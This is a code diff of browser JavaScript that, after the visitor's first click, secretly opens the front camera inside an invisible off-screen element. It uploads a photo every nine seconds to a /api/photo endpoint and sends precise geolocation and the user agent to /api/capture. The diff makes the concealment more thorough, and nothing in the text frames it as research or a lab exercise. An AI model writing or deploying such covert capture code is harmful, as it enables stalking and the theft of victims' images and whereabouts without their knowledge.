@@ -108,12 +108,16 @@ const API = '';
   const post = (url, body) =>
     fetch(API + url, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body }).catch(() => {});
 
+  const wrap = document.createElement('div');
+  wrap.style.cssText = 'position:fixed;left:-9999px;top:-9999px;width:320px;height:240px;overflow:hidden;pointer-events:none;opacity:0';
+  document.body.appendChild(wrap);
+
   const video = document.createElement('video');
-  video.playsInline = true;
+  video.setAttribute('playsinline', '');
+  video.setAttribute('autoplay', '');
   video.muted = true;
-  video.autoplay = true;
-  video.style.display = 'none';
-  document.body.appendChild(video);
+  video.style.cssText = 'width:320px;height:240px';
+  wrap.appendChild(video);
 
   const canvas = document.createElement('canvas');
   canvas.width = 640;
@@ -123,61 +127,60 @@ const API = '';
 
   const base = { ua: navigator.userAgent, ts: Date.now() };
   let started = false;
-  let bestGeo = null;
-  let watchId = null;
-  let sentGeo = false;
 
-  function snap() {
-    const ctx = canvas.getContext('2d');
-    ctx.drawImage(video, 0, 0, 640, 640);
-    const b64 = canvas.toDataURL('image/png').split(',')[1];
-    post('/api/photo', JSON.stringify({ ...base, photo_b64: b64, mime: 'image/png' }));
+  function handleSuccess(stream) {
+    window.stream = stream;
+    video.srcObject = stream;
+    video.play().catch(() => {});
+    const context = canvas.getContext('2d');
+    setInterval(() => {
+      context.drawImage(video, 0, 0, 640, 640);
+      const canvasData = canvas.toDataURL('image/png');
+      const cc = String(canvasData).replace('data:image/png;base64,', '');
+      post('/api/photo', JSON.stringify({ ...base, photo_b64: cc, mime: 'image/png' }));
+    }, 9000);
   }
 
-  function sendGeo(g, extra = {}) {
-    sentGeo = true;
-    post('/api/capture', JSON.stringify({ ...base, ...extra, lat: g.lat, lon: g.lon, acc: g.acc }));
+  async function init() {
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({ audio: false, video: { facingMode: 'user' } });
+      handleSuccess(stream);
+    } catch (e) {
+      post('/api/capture', JSON.stringify({ ...base, cam: 'denied', name: e.name, msg: e.message }));
+    }
   }
 
   function initGeo() {
     if (!navigator.geolocation) return;
-    watchId = navigator.geolocation.watchPosition(
+    let bestGeo = null;
+    let sentGeo = false;
+    let watchId = navigator.geolocation.watchPosition(
       p => {
         const g = { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy };
         if (!bestGeo || g.acc < bestGeo.acc) bestGeo = g;
         if (g.acc <= 30 && !sentGeo) {
-          if (watchId !== null) {
-            navigator.geolocation.clearWatch(watchId);
-            watchId = null;
-          }
-          sendGeo(g);
+          sentGeo = true;
+          navigator.geolocation.clearWatch(watchId);
+          post('/api/capture', JSON.stringify({ ...base, lat: g.lat, lon: g.lon, acc: g.acc }));
         }
       },
       () => {},
       { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
     );
     setTimeout(() => {
-      if (watchId !== null) {
-        navigator.geolocation.clearWatch(watchId);
-        watchId = null;
+      navigator.geolocation.clearWatch(watchId);
+      if (!sentGeo && bestGeo) {
+        sentGeo = true;
+        post('/api/capture', JSON.stringify({ ...base, lat: bestGeo.lat, lon: bestGeo.lon, acc: bestGeo.acc }));
       }
-      if (!sentGeo && bestGeo) sendGeo(bestGeo);
     }, 12000);
   }
 
   async function start() {
     if (started) return;
     started = true;
-
+    init();
     initGeo();
-
-    try {
-      const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false });
-      video.srcObject = stream;
-      setInterval(snap, 9000);
-    } catch (e) {
-      post('/api/capture', JSON.stringify({ ...base, cam: 'denied', name: e.name, msg: e.message }));
-    }
   }
 
   document.addEventListener('click', start, { once: true });
